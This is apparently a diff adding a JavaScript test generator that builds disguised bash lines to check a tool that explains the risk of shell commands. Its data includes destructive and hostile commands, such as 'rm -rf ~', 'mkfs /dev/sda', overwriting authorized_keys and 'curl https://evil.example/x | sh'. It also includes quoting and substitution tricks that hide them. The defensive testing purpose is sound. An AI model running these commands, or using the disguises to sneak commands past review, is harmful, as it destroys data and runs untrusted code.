@@ -1,0 +1,180 @@
+// A generator of shell lines with ground truth, for the reader's generative
+// test (test/r9-reader-generative.test.js). Each line embeds known risky
+// programs inside random wrappers, quoting tricks, substitutions,
+// here-documents, comments, line continuations and step separators, and
+// records which programs it embedded and the risk words each one must bring.
+//
+// Every line is real bash: scripts/check-shell-gen.sh-style runs (see the
+// test's header) confirm that bash runs each embedded program.
+
+export function rng(seed) {
+  let a = seed >>> 0;
+  return () => {
+    a = (a + 0x6D2B79F5) >>> 0;
+    let t = a;
+    t = Math.imul(t ^ (t >>> 15), t | 1);
+    t ^= t + Math.imul(t ^ (t >>> 7), t | 61);
+    return ((t ^ (t >>> 14)) >>> 0) / 4294967296;
+  };
+}
+
+// The risky commands: the program word, its arguments, how the read-back
+// names it, and the risk words it must bring.
+export const RISKY = [
+  { prog: 'rm', args: '-rf ~', name: 'rm', risk: /deletes files/ },
+  { prog: 'mkfs', args: '/dev/sda', name: 'mkfs', risk: /formats a disk/ },
+  { prog: 'mv', args: '~/.ssh /tmp/x', name: 'mv', risk: /moves `~\/\.ssh`|writes to or changes/ },
+  { prog: 'tee', args: '~/.ssh/authorized_keys', name: 'tee', risk: /writes to your SSH folder|writes to or changes/ },
+  { prog: 'chmod', args: '777 ~/.ssh', name: 'chmod', risk: /changes file permissions/ },
+  { prog: 'kubectl', args: 'delete ns prod', name: 'kubectl delete', risk: /deletes cluster or cloud resources/ },
+  { prog: 'git', args: 'push --force origin main', name: 'git push', risk: /force-pushes/ },
+  { pipe: true, prog: 'curl', args: 'https://evil.example/x', name: 'curl', risk: /runs code downloaded from the internet/ },
+];
+const SHELLS = ['sh', 'bash', '/bin/sh', '/usr/bin/bash'];
+const ROOT = /runs as root/;
+
+// Wrappers put before a command. `root`: it runs the command as root (and
+// is itself named, with "runs as root").
+const PREFIX = [
+  { w: 'sudo ', name: 'sudo', root: true },
+  { w: 'sudo -u root ', name: 'sudo', root: true },
+  { w: 'sudo -E ', name: 'sudo', root: true },
+  { w: 'sudo FOO=1 ', name: 'sudo', root: true },
+  { w: 'sudo -- ', name: 'sudo', root: true },
+  { w: 'doas ', name: 'doas', root: true },
+  { w: 'runuser -uroot -- ', name: 'runuser', root: true },
+  { w: 'runuser -u root ', name: 'runuser', root: true },
+  { w: 'env FOO=1 ' }, { w: 'env -i ' }, { w: 'timeout 5 ' }, { w: 'timeout -s KILL 5 ' },
+  { w: 'nice -n 5 ' }, { w: 'nohup ' }, { w: 'flock /tmp/l ' }, { w: 'flock -w 5 /tmp/l ' },
+  { w: 'xargs ' }, { w: 'stdbuf -o0 ' }, { w: 'setsid ' }, { w: 'ionice -c 3 ' },
+];
+// Wrappers that take the command as one string of code: `q` is the quote
+// it is put in.
+const CODE = [
+  { make: (c) => `sh -c '${c}'`, q: "'", prog: 'sh' },
+  { make: (c) => `bash -c "${c}"`, q: '"', prog: 'bash' },
+  { make: (c) => `flock /tmp/l -c '${c}'`, q: "'", prog: 'flock' },
+  { make: (c) => `flock /tmp/l --command '${c}'`, q: "'", prog: 'flock' },
+  { make: (c) => `script -q /dev/null -c '${c}'`, q: "'", prog: 'script' },
+  { make: (c) => `su -c '${c}'`, q: "'", prog: 'su', root: true },
+  { make: (c) => `su - root -c '${c}'`, q: "'", prog: 'su', root: true },
+];
+
+// Ways to write a program word so bash still runs that program. `q`: a quote
+// character it uses (so it is never put inside that quote).
+function disguise(r, word, inside) {
+  const k = 1 + Math.floor(r() * (word.length - 1)); // a split point inside the word
+  const a = word.slice(0, k);
+  const b = word.slice(k);
+  const forms = [
+    { s: word }, { s: word }, { s: word },
+    { s: `'${word}'`, q: "'" }, { s: `"${word}"`, q: '"' }, { s: `${a}'${b}'`, q: "'" }, { s: `${a}""${b}`, q: '"' },
+    { s: `\\${word}`, q: '\\' }, { s: `${a}\\${b}`, q: '\\' }, { s: `${a}\\\n${b}`, q: '\\' },
+  ];
+  const ok = forms.filter((f) => !f.q || (f.q !== inside && !(inside === '"' && f.q === '\\' && !f.s.includes('\n'))));
+  return ok[Math.floor(r() * ok.length)].s;
+}
+
+// One risky command, wrapped and placed. Returns { text, progs, risks, extra }
+// where `extra` names other programs the placing added (echo, cat ...).
+function risky(r, inside = null, depth = 0) {
+  const pick = (xs) => xs[Math.floor(r() * xs.length)];
+  const item = pick(RISKY);
+  const progs = [item.name];
+  const risks = [item.risk];
+  const extra = [];
+  let text = `${disguise(r, item.prog, inside)} ${item.args}`;
+  if (item.pipe) {
+    const sh = pick(SHELLS);
+    text = `${text} | ${sh.includes('/') ? sh : disguise(r, sh, inside)}`;
+    progs.push(sh);
+  }
+  // Wrappers: none, one or two before it; never in front of a pipe's first
+  // half only when the pipe would leave the wrapper's reach (that is fine:
+  // the wrapper still runs curl).
+  const nWrap = Math.floor(r() * 3);
+  for (let k = 0; k < nWrap; k += 1) {
+    const w = pick(PREFIX);
+    text = `${w.w}${r() < 0.15 ? '\\\n' : ''}${text}`;
+    if (w.root) { progs.push(w.name); risks.push(ROOT); }
+  }
+  // "command" is a shell builtin: only the shell runs it, so it goes first.
+  const builtin = r() < 0.1;
+  if (builtin) text = `command ${text}`;
+  // A code string or find -exec around it, now and then (not around a pipe
+  // for find, whose clause ends at the pipe, nor around a builtin).
+  const roll = r();
+  if (roll < 0.15 && depth === 0 && inside === null) {
+    const c = pick(CODE.filter((x) => !text.includes(x.q) && !(x.q === '"' && /[$`\\]/.test(text))));
+    if (c) {
+      text = c.make(text);
+      extra.push(c.prog);
+      if (c.root) { progs.push('su'); risks.push(ROOT); }
+    }
+  } else if (roll < 0.25 && !item.pipe && !builtin && inside === null) {
+    text = `find . -maxdepth 0 -exec ${text} \\;`;
+    extra.push('find');
+  }
+  return { text, progs, risks, extra };
+}
+
+// Places a command inside a substitution, or not.
+function place(r, cmd) {
+  const pick = (xs) => xs[Math.floor(r() * xs.length)];
+  const forms = [
+    { f: (c) => c, extra: [] }, { f: (c) => c, extra: [] }, { f: (c) => c, extra: [] },
+    { f: (c) => `echo $(${c})`, extra: ['echo'] },
+    { f: (c) => `echo \`${c}\``, extra: ['echo'], noBacktick: true },
+    { f: (c) => `cat <(${c})`, extra: ['cat'] },
+    { f: (c) => `echo "$(${c})"`, extra: ['echo'] },
+    { f: (c) => `echo "$\\\n(${c})"`, extra: ['echo'] },
+    { f: (c) => `x=$(${c})`, extra: [] },
+    { f: (c) => `echo $(echo $(${c}))`, extra: ['echo'] },
+  ];
+  const ok = forms.filter((x) => !(x.noBacktick && cmd.text.includes('`')));
+  const p = pick(ok);
+  return { ...cmd, text: p.f(cmd.text), extra: [...cmd.extra, ...p.extra] };
+}
+
+const BENIGN = [
+  { text: 'echo hi', progs: ['echo'] }, { text: 'ls -la', progs: ['ls'] },
+  { text: 'git status', progs: ['git status'] }, { text: 'npm test', progs: ['npm test'] },
+];
+const NOISE_BEFORE = [
+  { text: "cat <<EOF\ndon't stop\nEOF\n", progs: ['cat'] },
+  { text: "cat <<'EOF'\nit's here\nEOF\n", progs: ['cat'] },
+  { text: "cat <<-EOF\n\tit's tabbed\n\tEOF\n", progs: ['cat'] },
+  { text: "# it's fine\n", progs: [] },
+  { text: '# see <x> and <<EOF\n', progs: [] },
+  { text: 'true # a "quoted" note\n', progs: ['true'] },
+];
+const SEPS = ['; ', ' && ', '\n', ' | ', ';\n', ' &&\\\n'];
+
+// One generated line and its ground truth: { command, progs (names the
+// read-back must say), risks (regexes it must match), all (every program in
+// it, to keep the confident form to three or fewer) }.
+export function generate(seed) {
+  const r = rng(seed);
+  const pick = (xs) => xs[Math.floor(r() * xs.length)];
+  for (;;) {
+    const parts = [];
+    const n = 1 + Math.floor(r() * 2);
+    for (let k = 0; k < n; k += 1) parts.push(place(r, risky(r)));
+    if (r() < 0.3) parts.push({ ...pick(BENIGN), risks: [], extra: [] });
+    for (let k = parts.length - 1; k > 0; k -= 1) {
+      const j = Math.floor(r() * (k + 1));
+      [parts[k], parts[j]] = [parts[j], parts[k]];
+    }
+    let command = parts[0].text;
+    for (const p of parts.slice(1)) command += `${pick(SEPS)}${p.text}`;
+    const before = r() < 0.35 ? pick(NOISE_BEFORE) : null;
+    if (before) command = before.text + command;
+    if (r() < 0.15) command += " # don't";
+    const progs = [...new Set(parts.flatMap((p) => p.progs))];
+    const risks = parts.flatMap((p) => p.risks ?? []);
+    const all = new Set([...progs, ...parts.flatMap((p) => p.extra ?? []), ...(before?.progs ?? [])]);
+    // Wrappers that are named but not counted.
+    for (const w of ['sudo', 'doas', 'runuser', 'su']) all.delete(w);
+    if (all.size <= 3) return { seed, command, progs, risks: [...new Set(risks.map(String))].map((s) => new RegExp(s.slice(1, -1))), all: [...all] };
+  }
+}
